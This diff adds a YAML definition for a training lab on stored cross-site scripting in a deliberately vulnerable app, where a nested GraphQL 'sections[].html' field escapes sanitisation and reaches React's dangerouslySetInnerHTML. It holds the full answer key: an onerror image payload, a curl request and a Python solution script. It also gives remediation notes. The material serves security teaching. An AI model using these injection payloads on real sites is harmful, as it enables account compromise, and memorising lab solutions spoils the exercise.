@@ -1,0 +1,256 @@
+id: graphql-spotlight-nested-html
+order: 75
+title: Union-typed bodies in a React spotlight
+category: graphql-api
+technique: framework
+api: graphql
+api_entry:
+  type: GraphQL API
+  endpoint: /graphql
+  docs: introspection
+difficulty: very-hard
+summary: Spotlight posts are drawn by a React widget. Their bodies come in more than one shape, and rich text is sanitised.
+description: |
+  The **Spotlight** page shows team news, drawn by a React widget from the GraphQL API. A post's body can be plain
+  text or rich text; the API sanitises rich text when a post is published, and React escapes everything else.
+  Some posts come from the newsletter editor, which writes bodies of its own shape.
+
+  Make script run when **Priya Shah** opens **Spotlight** (`/spotlight`).
+application:
+  feature: Spotlight (React widget)
+  route: /spotlight
+  method: GraphQL mutation publishSpotlight → GET /spotlight (React widget queries spotlightPosts)
+vulnerable_input:
+  source: GraphQL mutation publishSpotlight, SpotlightInput
+  name: body.sections[].html
+output_context: React dangerouslySetInnerHTML (the component chosen by __typename)
+sink: 'src/client/spotlight.jsx — <div dangerouslySetInnerHTML={{ __html: s.html }} /> in the SectionedBody component; spotlightSections() in src/graphql/workspace.js stores the html'
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-1287
+    name: Improper Validation of Specified Type of Input
+  - id: CWE-116
+    name: Improper Encoding or Escaping of Output
+learning_objectives:
+- Read input types and unions with introspection, down to every nested field.
+- See how a client picks a React component from __typename.
+- Find the field a sanitiser never visits.
+prerequisites:
+- Completed "React dangerouslySetInnerHTML with Markdown messages".
+- Completed "Stored XSS through a GraphQL mutation".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views Spotlight.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/spotlight$
+  victim_steps:
+  - login: victim
+  - goto: /spotlight
+  - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset graphql-spotlight-nested-html). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "graphql-spotlight-nested-html", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/graphql/workspace.js
+  region: lab:graphql-spotlight-nested-html
+  vulnerable: publishSpotlight sanitises body.html. Sections "come from the newsletter editor, which produces clean HTML", so each section's html is stored as sent; the widget renders SectionedBody bodies with dangerouslySetInnerHTML.
+  secure: Every HTML value is sanitised with the rich-text policy, however deep it sits in the input.
+  secure_reference: services/app/src/graphql/workspace.js (#region lab:graphql-spotlight-nested-html, secure branch)
+  data_flow:
+  - 'Discovery: introspection of SpotlightBodyInput (text, html, sections) and the SpotlightBody union (TextBody, RichBody, SectionedBody)'
+  - 'Source: publishSpotlight(input: {body: {sections: [{heading, html}]}})'
+  - 'Filter: sanitizeRichText() on body.html only'
+  - 'Storage: spotlight_posts.body (JSON) → resolved as SectionedBody'
+  - 'Sink: the React widget picks BODIES[__typename]; SectionedBody renders each section with dangerouslySetInnerHTML'
+  root_cause: |
+    Sanitising was tied to one field name instead of to every value that will be rendered as HTML. React escapes
+    by default, so the one place it does not was the only place that mattered.
+  remediation: |
+    Sanitise (or refuse) every HTML-bearing field of every input type, nested ones included; better, sanitise in the
+    component that renders it, right before dangerouslySetInnerHTML.
+hints:
+- Introspect the input type of publishSpotlight all the way down, and the type of a post's body.
+- Rich text is sanitised. Is every field that can hold HTML rich text?
+- The widget chooses a component per body type. Which of them uses dangerouslySetInnerHTML?
+solution:
+  payload: '{"sections": [{"heading": "Highlights", "html": "<p>Five new carriers.</p><img src=x onerror=alert(document.domain)>"}]}'
+  walkthrough: |
+    1. (Requests below use an API key from **Developers** as `$KEY`; the GraphQL explorer at `/graphql` works too.) Introspection: `SpotlightBodyInput` has `text`, `html` and `sections` (`SpotlightSectionInput`:
+       `heading`, `html`); `SpotlightBody` is a union of `TextBody`, `RichBody` and `SectionedBody`.
+    2. A `body.html` with an image handler comes back sanitised (`<img src="x" />`).
+    3. A section's `html` is stored as sent:
+       `request.json`:
+       ```json
+       {
+        "query": "mutation P($input: SpotlightInput!) { publishSpotlight(input: $input) { slug body { __typename } } }",
+        "variables": {
+         "input": {
+          "title": "Carrier week",
+          "body": {
+           "sections": [
+            {
+             "heading": "Highlights",
+             "html": "<p>Five new carriers.</p><img src=x onerror=alert(document.domain)>"
+            }
+           ]
+          }
+         }
+        }
+       }
+       ```
+       ```
+       curl -X POST http://localhost:8280/graphql -H "Authorization: Bearer $KEY" -H "Content-Type: application/json" --data @request.json
+       ```
+       → `__typename: "SectionedBody"`.
+    4. The widget renders `SectionedBody` with `dangerouslySetInnerHTML`. Run the victim simulation: Priya opens
+       Spotlight and the dialog opens.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """Union-typed bodies in a React spotlight: solution script.
+
+    Spotlight bodies are plain text, rich text or sections. The API sanitises body.html; React escapes text. A
+    section's html is nested one level deeper, is never sanitised, and the widget picks the sections component from
+    __typename and inserts each section with dangerouslySetInnerHTML."""
+    LAB = 'graphql-spotlight-nested-html'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+
+    def gql(session, query, variables=None):
+        """POST one GraphQL request; returns the JSON answer ({data, errors})."""
+        body = {'query': query, **({'variables': variables} if variables else {})}
+        return session.json('POST', '/graphql', body)[2]
+
+
+    def fields_of(session, type_name):
+        """Introspection: the fields (or input fields) of a type, with descriptions."""
+        t = gql(session, '{ __type(name: "%s") { fields { name description } inputFields { name description } } }' % type_name)['data']['__type']
+        return {f['name']: f['description'] for f in (t['fields'] or t['inputFields'] or [])}
+
+    PUBLISH = 'mutation P($input: SpotlightInput!) { publishSpotlight(input: $input) { slug body { __typename ... on RichBody { html } ... on SectionedBody { sections { html } } } } }'
+    IMG = '<img src=x onerror=alert(document.domain)>'
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. Introspection: SpotlightBodyInput has text, html and sections; SpotlightBody is a union of three types.')
+    print('  ', fields_of(alex, 'SpotlightBodyInput'))
+
+    step('2. body.html is sanitised.')
+    out = gql(alex, PUBLISH, {'input': {'title': 'Probe', 'body': {'html': f'<p>Hi</p>{IMG}'}}})
+    print('  ', out['data']['publishSpotlight']['body'])
+
+    step('3. A section\'s html is not.')
+    out = gql(alex, PUBLISH, {'input': {'title': 'Carrier week', 'body': {'sections': [{'heading': 'Highlights', 'html': f'<p>Five new carriers.</p>{IMG}'}]}}})
+    print('  ', out['data']['publishSpotlight']['body'])
+
+    step('4. Priya opens Spotlight.')
+    hits = run_victim()
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /spotlight
+  - api:
+      method: POST
+      path: /graphql
+      json:
+        query: 'mutation P($input: SpotlightInput!) { publishSpotlight(input: $input) { slug body { __typename } } }'
+        variables:
+          input:
+            title: Carrier week
+            body:
+              sections:
+              - heading: Highlights
+                html: <p>Five new carriers.</p><img src=x onerror=alert(document.domain)>
